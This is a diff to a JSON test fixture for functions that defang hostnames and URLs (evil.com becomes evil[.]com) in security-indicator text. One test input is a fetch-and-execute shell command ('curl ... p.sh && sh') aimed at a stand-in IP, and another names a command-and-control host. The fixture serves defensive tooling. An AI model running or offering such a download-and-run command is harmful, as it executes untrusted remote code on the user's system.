@@ -3,7 +3,7 @@
   {"fn": "defang", "name": "cdn.example.com", "in": "cdn.example.com", "out": "cdn.example[.]com"},
   {"fn": "defang", "name": "login.secure-update.net", "in": "login.secure-update.net", "out": "login.secure-update[.]net"},
   {"fn": "defang", "name": "api.app.example.com", "in": "api.app.example.com", "out": "api[.]app.example[.]com"},
-  {"fn": "defang", "name": "mail.evil.co.uk", "in": "mail.evil.co.uk", "out": "mail.evil.co[.]uk"},
+  {"fn": "defang", "name": "mail.evil.co.uk", "in": "mail.evil.co.uk", "out": "mail.evil[.]co[.]uk"},
   {"fn": "defang", "name": "www.google.com", "in": "www.google.com", "out": "www[.]google[.]com"},
   {"fn": "defang", "name": "evil.com:8443", "in": "evil.com:8443", "out": "evil[.]com:8443"},
   {"fn": "defang", "name": "203.0.113.5", "in": "203.0.113.5", "out": "203.0.113[.]5"},
@@ -25,5 +25,11 @@
   {"fn": "backstop", "name": "URL embedded in a file path", "in": "/sdcard/Download/http://example.com/a.apk", "out": "/sdcard/Download/hxxp://example[.]com/a.apk"},
   {"fn": "backstop", "name": "URL inside a command line", "in": "curl -o /x https://203.0.113.7:8080/p.sh && sh /x", "out": "curl -o /x hxxps://203.0.113[.]7:8080/p.sh && sh /x"},
   {"fn": "backstop", "name": "bare host is not a URL", "in": "example.com", "out": "example.com"},
-  {"fn": "backstop", "name": "already defanged", "in": "run hxxp://example[.]com/a now", "out": "run hxxp://example[.]com/a now"}
+  {"fn": "backstop", "name": "already defanged", "in": "run hxxp://example[.]com/a now", "out": "run hxxp://example[.]com/a now"},
+  {"fn": "defang", "name": "api.io.example.com", "in": "api.io.example.com", "out": "api[.]io.example[.]com"},
+  {"fn": "defang", "name": "evil.com.cn", "in": "evil.com.cn", "out": "evil[.]com[.]cn"},
+  {"fn": "backstop", "name": "content URI untouched", "in": "content://sms/x", "out": "content://sms/x"},
+  {"fn": "backstop", "name": "file URI untouched", "in": "file:///sdcard/a.txt", "out": "file:///sdcard/a.txt"},
+  {"fn": "backstop", "name": "intent URI untouched", "in": "intent://scan/#Intent;scheme=zxing;end", "out": "intent://scan/#Intent;scheme=zxing;end"},
+  {"fn": "backstop", "name": "ws and sftp", "in": "ws://c2.example.net/s sftp://203.0.113.9/f", "out": "ws[://]c2.example[.]net/s sftp[://]203.0.113[.]9/f"}
 ]
